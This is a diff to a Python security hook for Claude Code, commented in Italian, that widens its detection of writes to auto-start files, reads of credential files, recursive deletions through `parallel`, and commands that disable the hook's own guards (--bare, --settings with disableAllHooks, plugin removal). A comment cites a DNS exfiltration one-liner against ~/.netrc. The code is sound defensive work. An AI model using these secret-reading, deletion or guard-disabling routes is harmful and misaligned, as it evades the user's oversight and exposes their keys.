@@ -329,6 +329,23 @@ PERCORSI_PROTETTI = (
     ("avvio-automatico", "file-home", ".bash_login", "~/.bash_login", False),
     ("avvio-automatico", "file-home", ".profile", "~/.profile", False),
     ("avvio-automatico", "file-home", ".config/fish/config.fish", "~/.config/fish/config.fish", False),
+    # 23/12/2026 (rilievo GU-06): altri file che partono da soli. Gli script python della persona, che /fine e
+    # /monitor eseguono, e i ponti che dichiarano quale comando lanciare; i pezzi di fish; gli altri file di zsh e
+    # bash; la config di ssh, dove ProxyCommand e Match exec sono comandi; i server MCP di un progetto, che Claude
+    # Code avvia; gli hook di husky; il lanciatore delle sessioni di Volta.
+    ("avvio-automatico", "nome-cartella", "personale/*.py", "~/.claude/personale/fine-coda.py", False),
+    ("avvio-automatico", "file-claude", "personale/monitor/ponti.json", "~/.claude/personale/monitor/ponti.json", False),
+    ("avvio-automatico", "albero-home", ".config/fish/conf.d", "~/.config/fish/conf.d/x.fish", False),
+    ("avvio-automatico", "albero-home", ".config/fish/functions", "~/.config/fish/functions/x.fish", False),
+    ("avvio-automatico", "file-home", ".zlogout", "~/.zlogout", False),
+    ("avvio-automatico", "file-home", ".bash_logout", "~/.bash_logout", False),
+    ("avvio-automatico", "file-home", ".bash_aliases", "~/.bash_aliases", False),
+    ("avvio-automatico", "file-home", ".ssh/config", "~/.ssh/config", False),
+    ("avvio-automatico", "albero-home", ".ssh/config.d", "~/.ssh/config.d/x", False),
+    ("avvio-automatico", "nome-ovunque", ".mcp.json", "progetto/.mcp.json", False),
+    ("avvio-automatico", "pezzo", ".husky", "progetto/.husky/pre-commit", False),
+    ("avvio-automatico", "file-home", ".config/herdr-app/volta-claude", "~/.config/herdr-app/volta-claude", False),
+    ("avvio-automatico", "file-home", ".config/herdr-app/volta-nascita.sh", "~/.config/herdr-app/volta-nascita.sh", False),
 )
 # Come ogni regola tratta le maiuscole, uguale a prima della tabella. Nel predicato "piega" confronta con
 # _piega (macOS e Windows ignorano le maiuscole, finding 11), "nome" mette in minuscolo solo il nome del
@@ -458,7 +475,9 @@ _SECRET_PATH_ALTRE = (
     r"\.config/gh/hosts\.yml|\.npmrc|\.claude/data/credentials/|"
     r"\.docker/config\.json|\.kube/config|"
     # 4/12/2026 (revisione, rilievi 5 e 14): le credenziali di rclone e di gcloud.
-    r"rclone\.conf(?![\w.-])|\.config/gcloud/")
+    r"rclone\.conf(?![\w.-])|\.config/gcloud/|"
+    # 23/12/2026 (rilievo GU-07): le password di Postgres e il token di Codex.
+    r"\.pgpass(?![\w.-])|\.codex/auth\.json")
 # Le alternative `testa[^\s'"]*fine`: dalla testa la corsa arriva all'ultima fine della parola.
 _SECRET_PATH_CODE = (
     (r"(?<!\s)service-account", r"\.json"), (r"(?<!\s)client_secret", r"\.json"),
@@ -537,7 +556,8 @@ SECRET_PATH_RE = _PercorsiSegreti(_SECRET_PATH_ALTRE, _SECRET_PATH_CODE)
 # (17/10/2026, #3506). Non .env.example e simili, non process.env. Come destinazione di una copia
 # (`cp .env.example .env`) si scrive, non si legge: vedi _reads_secret_flat.
 # Il suffisso d'esempio vale anche dopo altri pezzi del nome: `.env.production.example` (#5263).
-ENV_RE = re.compile(r"(?<![\w.])\.env\b(?![\w.-]*\.(?:example|sample|template|dist)(?![\w.-]))", re.IGNORECASE)
+# Dal 23/12/2026 (GU-07) anche .envrc di direnv e .dev.vars di wrangler, che portano le stesse chiavi.
+ENV_RE = re.compile(r"(?<![\w.])\.(?:env|envrc|dev\.vars)\b(?![\w.-]*\.(?:example|sample|template|dist)(?![\w.-]))", re.IGNORECASE)
 # Un file d'esempio non porta segreti: `docs/credentials.json.example` (review del 10/11/2026, problema 12).
 _ESEMPIO = re.compile(r"\.(?:example|sample|template|dist)['\"]?$", re.IGNORECASE)
 _PEM_PRIVATO = re.compile(r"key|priv|secret", re.IGNORECASE)
@@ -596,8 +616,8 @@ _SECRET_REDIR_RE = re.compile(
     r"token_cache\.json|client_secret|\.claude/data/credentials/|"
     # 21/11/2026 (#6259, S13): `dig "$(base64 < ~/.netrc).host"` porta fuori il file senza un lettore
     r"\.netrc(?![\w.-])|\.npmrc(?![\w.-])|\.kube/config(?![\w.-])|\.docker/config\.json|\.config/gh/hosts\.yml|"
-    r"\.(?:zsh|bash)_history|rclone\.conf|"
-    r"(?<![\w.])\.env\b(?!\.(?:example|sample|template|dist)\b))",
+    r"\.(?:zsh|bash)_history|rclone\.conf|\.pgpass(?![\w.-])|\.codex/auth\.json|"
+    r"(?<![\w.])\.(?:env|envrc|dev\.vars)\b(?!\.(?:example|sample|template|dist)\b))",
     re.IGNORECASE,
 )
 
@@ -765,7 +785,7 @@ def _reads_secret(command: str) -> bool:
 # chiede qualunque sia il programma. Passano solo i programmi che non stampano il contenuto (elenco chiuso).
 _SEGRETI_CASA = re.compile(r"^(?:\.ssh(?:/.*)?|\.aws/(?!config$).+|\.gnupg(?:/.*)?|\.netrc|\.secrets(?:/.*)?|"
                            r"\.git-credentials|\.claude/data/credentials(?:/.*)?|\.config/gh/hosts\.yml|"
-                           r"\.docker/config\.json|\.kube/config|\.pypirc|\.npmrc|\.claude\.json|"
+                           r"\.docker/config\.json|\.kube/config|\.pypirc|\.npmrc|\.claude\.json|\.pgpass|\.codex/auth\.json|"
                            # 21/11/2026 (#6259, S6): la cronologia della shell e dei client tiene i token scritti
                            # a mano in un comando.
                            r"\.(?:zsh_history|zhistory|bash_history|sh_history|psql_history|mysql_history|"
@@ -785,7 +805,7 @@ _INNOCUI_SEGRETI = frozenset("ls stat chmod chown chgrp mkdir rmdir touch test [
                              "exa eza tree xattr".split())
 _GLOB_CARATTERI = re.compile(r"[*?\[]")
 # Gli stessi segreti di _SEGRETI_CASA, come elenchi: un glob si confronta pezzo per pezzo con ognuno (#6279).
-_SEGRETI_CASA_FILE = (".netrc", ".git-credentials", ".pypirc", ".npmrc", ".claude.json", ".config/gh/hosts.yml",
+_SEGRETI_CASA_FILE = (".netrc", ".pgpass", ".codex/auth.json", ".git-credentials", ".pypirc", ".npmrc", ".claude.json", ".config/gh/hosts.yml",
                       ".docker/config.json", ".kube/config", ".local/share/fish/fish_history",
                       ".config/rclone/rclone.conf", ".claude/.credentials.json") + _CRONOLOGIE
 _SEGRETI_CASA_CARTELLE = (".ssh", ".aws", ".gnupg", ".secrets", ".claude/data/credentials", ".config/gcloud")
@@ -857,7 +877,7 @@ def _segreto_di_casa(p: str, cartella: bool = False, punto: bool = False) -> boo
     if cartella and rel in _SEGRETI_CASA_CARTELLE:
         return True
     if not _GLOB_CARATTERI.search(rel):
-        return "/" in rel or rel in (".netrc", ".git-credentials", ".pypirc", ".npmrc", ".claude.json") + _CRONOLOGIE \
+        return "/" in rel or rel in (".netrc", ".pgpass", ".git-credentials", ".pypirc", ".npmrc", ".claude.json") + _CRONOLOGIE \
             if _SEGRETI_CASA.match(rel) and not _SSH_PUBBLICI.match(rel) else False
     # un glob: conta se un segreto ci rientra, pezzo per pezzo (`.[s]sh/id_*`, `.s?h/github`, `.np?rc`,
     # `.d*/c*.json`). Dal 21/11/2026 (#6279) anche i file fuori dalle cartelle dei segreti e, per chi legge
@@ -996,6 +1016,43 @@ def _segreti_risolti(command: str, cwd: str, profondita: int = 0) -> bool:
                                 return True
                     except OSError:
                         pass
+    return False
+
+
+_VARIABILE_SOLA = re.compile(r"\$\{?([A-Za-z_]\w*)\}?")
+
+
+def _segreto_di_progetto_indiretto(testo: str) -> bool:
+    """True se un lettore apre un file di segreti che il suo argomento non nomina (23/12/2026, rilievo GU-07): la
+    variabile di un ciclo (`for f in .env a.txt; do cat "$f"`), una variabile assegnata (`F=.env; cat $F`), una
+    versione in git (`git show HEAD:.env`, `git cat-file -p main:api/.env`)."""
+    valori = {n: [v] for n, v in _ASSEGNATE.items() if v}
+    for m in _FOR_IN.finditer(testo):
+        try:
+            valori.setdefault(m.group(1), []).extend(_fc.parole(m.group(2)))
+        except ValueError:
+            valori.setdefault(m.group(1), []).extend(m.group(2).split())
+    segrete = {n for n, voci in valori.items() if any(_segreto_di_progetto(p) for v in voci for p in _espandi_graffe(v))}
+    for nome, args in _comandi_ovunque(testo):
+        nome = _fc._nome(nome)
+        if nome == "git":
+            sotto = [a for a in args if not a.startswith("-")]
+            if ("show" in sotto or "cat-file" in sotto) and any(
+                    ":" in a and _segreto_di_progetto(a.split(":", 1)[1]) for a in sotto):
+                return True
+            continue
+        if not segrete or nome not in _READ_BINS:
+            continue
+        if nome in ("grep", "egrep", "fgrep", "rg") and any(_GREP_SOLO_METADATI.match(t) for t in args):
+            continue
+        letti = _senza_pattern(nome, args)
+        if nome in ("cp", "rsync", "scp") and len(letti) >= 2:
+            letti = letti[:-1]  # la destinazione si scrive
+        for a in letti:
+            for v in _VARIABILE_SOLA.finditer(a):
+                # `"$f.example"`, `"$D/.env.example"`: conta il nome che ne esce
+                if v.group(1) in segrete and not _ESEMPIO.search(a):
+                    return True
     return False
 
 
@@ -2575,7 +2632,8 @@ _CANCELLANO = frozenset(("rm", "unlink", "shred"))
 # Programmi che ne lanciano un altro: `-exec env rm` cancella come `-exec rm` (1/11/2026, F07).
 _INVOLUCRI = frozenset(_fc._WRAPPER | {"timeout", "time", "stdbuf", "ionice", "doas", "chrt", "taskset"})
 # Le loro opzioni che prendono un valore staccato (`sudo -u utente`, `nice -n 5`, `timeout -s KILL`).
-_INVOLUCRI_CON_VALORE = frozenset(("-u", "-g", "-n", "-p", "-C", "-h", "-U", "-s", "-k", "-c", "-o", "-e", "-i"))
+_INVOLUCRI_CON_VALORE = frozenset(("-u", "-g", "-n", "-p", "-C", "-h", "-U", "-s", "-k", "-c", "-o", "-e", "-i",
+                                   "-arch"))
 
 
 def _dopo_involucri(args):
@@ -4465,6 +4523,15 @@ def _rm_segments(command):
             if forma._ricorsivo(dopo):
                 out.append((None, cwd_decl))
             continue
+        if nome == "parallel" and not _innocuo(nome, args):
+            # `parallel rm -rf ::: tesi` (23/12/2026, GU-10): i bersagli stanno dopo `:::`, o arrivano dallo stdin
+            if ":::" not in args and any(n == "find" for n, _ in forma.programmi(command)):
+                continue  # `find … | parallel rm`: lo giudica la regola di find (_find_delete), come `find … | xargs`
+            for dentro, voci in forma.programmi(" ".join(_parallel_programma(args))):
+                if dentro == "rm" and forma._ricorsivo(voci):
+                    scritti = [a for a in args[args.index(":::") + 1:] if not a.startswith(":::")] if ":::" in args else None
+                    out.append((scritti, cwd_decl))
+            continue
         if nome == "rm":
             recursive = False
             targets = []
@@ -5755,6 +5822,69 @@ def _programma_nascosto(testo, command):
             "quali argomenti. Se hai un dubbio scegli No, e chiedi a Claude di scriverlo in chiaro, col nome del programma.")
 
 
+_CLAUDE_CON_VALORE = frozenset(("--settings", "--setting-sources"))
+
+
+def _settings_spegne(valore, testo, cwd) -> bool:
+    """True se il valore di `claude --settings` (JSON o file) spegne gli hook o il plugin di Arturo."""
+    grezzo = valore
+    if not valore.lstrip().startswith("{"):
+        p = _resolve(valore, cwd)
+        try:
+            with open(p, encoding="utf-8-sig") as fh:
+                grezzo = fh.read(1_000_000)
+        except (OSError, TypeError, ValueError):
+            return "disableAllHooks" in testo  # il file nasce nello stesso comando, o non si legge
+    try:
+        dati = json.loads(grezzo)
+    except ValueError:
+        return "disableAllHooks" in grezzo
+    if not isinstance(dati, dict):
+        return False
+    plugin = dati.get("enabledPlugins")
+    return bool(dati.get("disableAllHooks")) or (isinstance(plugin, dict) and any(
+        str(k).lower().startswith("arturo") and v is False for k, v in plugin.items()))
+
+
+def _spegne_arturo(testo, cwd):
+    """Come il comando toglie le protezioni di Arturo, detto per la persona, o None (23/12/2026, rilievo GU-04).
+    protect_claude_md.py ferma disableAllHooks scritto in un file: gli stessi effetti da riga di comando passavano."""
+    for parola, args in _comandi_ovunque(testo):
+        nome = _fc._nome(parola)
+        if nome in ("python", "python3", "py") and args:
+            script = next((k for k, a in enumerate(args) if not a.startswith("-")), None)
+            if script is None:
+                continue
+            nome, args = _fc._nome(args[script].replace("\\", "/")), args[script + 1:]
+        if nome in ("lascia.py", "sandbox.py", "impostazioni.py"):
+            nome, args = "arturo", [nome[:-3]] + args
+        if nome == "arturo":
+            if args[:1] == ["lascia"] and not {"--prova", "-h", "--help", "aiuto"} & set(args):
+                return "toglie Arturo da questo computer"
+            if args[:2] == ["sandbox", "spegni"]:
+                return "spegne la sandbox, che tiene i comandi lontani dalle tue chiavi"
+            if args[:2] == ["impostazioni", "togli"] and "--prova" not in args:
+                return "toglie dalle impostazioni i permessi e i blocchi di Arturo"
+        if nome != "claude":
+            continue
+        liberi = [a for a in args if not a.startswith("-")]
+        if liberi[:1] in (["plugin"], ["plugins"]) and {"disable", "uninstall", "remove", "rm"} & set(liberi[1:3]) and (
+                "--all" in args or "-a" in args or any(a.lower().startswith("arturo") for a in liberi[2:])):
+            return "spegne o toglie il plugin di Arturo"
+        for i, a in enumerate(args):
+            if a == "--bare" or a == "--safe-mode":
+                return f"apre Claude Code con {a}, cioè senza le guardie di Arturo"
+            chiave, uguale, valore = a.partition("=")
+            if chiave not in _CLAUDE_CON_VALORE:
+                continue
+            valore = valore if uguale else (args[i + 1] if i + 1 < len(args) else "")
+            if chiave == "--setting-sources" and "user" not in valore.split(","):
+                return "apre Claude Code senza le tue impostazioni, quindi senza le guardie di Arturo"
+            if chiave == "--settings" and _settings_spegne(valore, testo, cwd):
+                return "apre Claude Code con gli hook o il plugin di Arturo spenti"
+    return None
+
+
 def _inert_reference(command: str) -> bool:
     if re.search(r"[;&|]|\$\(|`|<\(|>\(", command):
         return False
@@ -5963,6 +6093,17 @@ def main() -> int:
             "solo se stai cambiando le impostazioni di proposito."
         )
 
+    # 2-ter) Il comando spegne Arturo -> ask (23/12/2026, rilievo GU-04).
+    try:
+        spegne = _spegne_arturo(testo, cwd)
+    except Exception:
+        spegne = None
+    if spegne:
+        return _ask("config",
+            f"Il comando {spegne}: da lì in poi Claude può fare senza conferma cose che adesso ti chiede. "
+            "Conferma solo se l'hai chiesto tu."
+        )
+
     # 2-bis) git init nella config che non è un repository -> ask (segnalazione n. 111).
     try:
         init_config = _git_init_in_config(testo, cwd)
@@ -6016,10 +6157,10 @@ def main() -> int:
     if PERSIST_WRITE_RE.search(dritto) or "avvio-automatico" in windows or \
             _writes_config(testo, cwd, _is_persistenza) or (codice and _dal_codice(_is_persistenza)):
         return _ask("avvio-automatico",
-            "Scrittura via shell su un git hook o su un servizio di avvio automatico "
-            "(LaunchAgents, systemd, autostart, la cartella Esecuzione automatica o un profilo "
-            "di PowerShell): il codice partirebbe da solo a ogni commit, a ogni accesso o a ogni "
-            "shell aperta. Conferma solo se l'hai chiesto tu."
+            "Scrittura via shell su un file che parte da solo: un git hook, un servizio di avvio "
+            "automatico, la configurazione della shell, di git o di ssh, un server MCP. Il codice "
+            "partirebbe a ogni commit, a ogni accesso, a ogni shell aperta o all'avvio di Claude Code. "
+            "Conferma solo se l'hai chiesto tu."
         )
     # Su Windows anche i programmi che registrano l'avvio: schtasks, reg, sc, PowerShell (HK-6).
     try:
@@ -6106,7 +6247,8 @@ def main() -> int:
         risolti = False
     # 21/11/2026 (#6259, S6): find che cerca le chiavi per nome e le fa leggere, e git che stampa la password.
     try:
-        risolti = risolti or _find_legge_segreti(testo) or _git_credenziali(testo)
+        risolti = risolti or _find_legge_segreti(testo) or _git_credenziali(testo) or \
+            _segreto_di_progetto_indiretto(testo)
     except Exception:
         pass
     if _reads_secret(command) or "segreto" in windows or risolti:
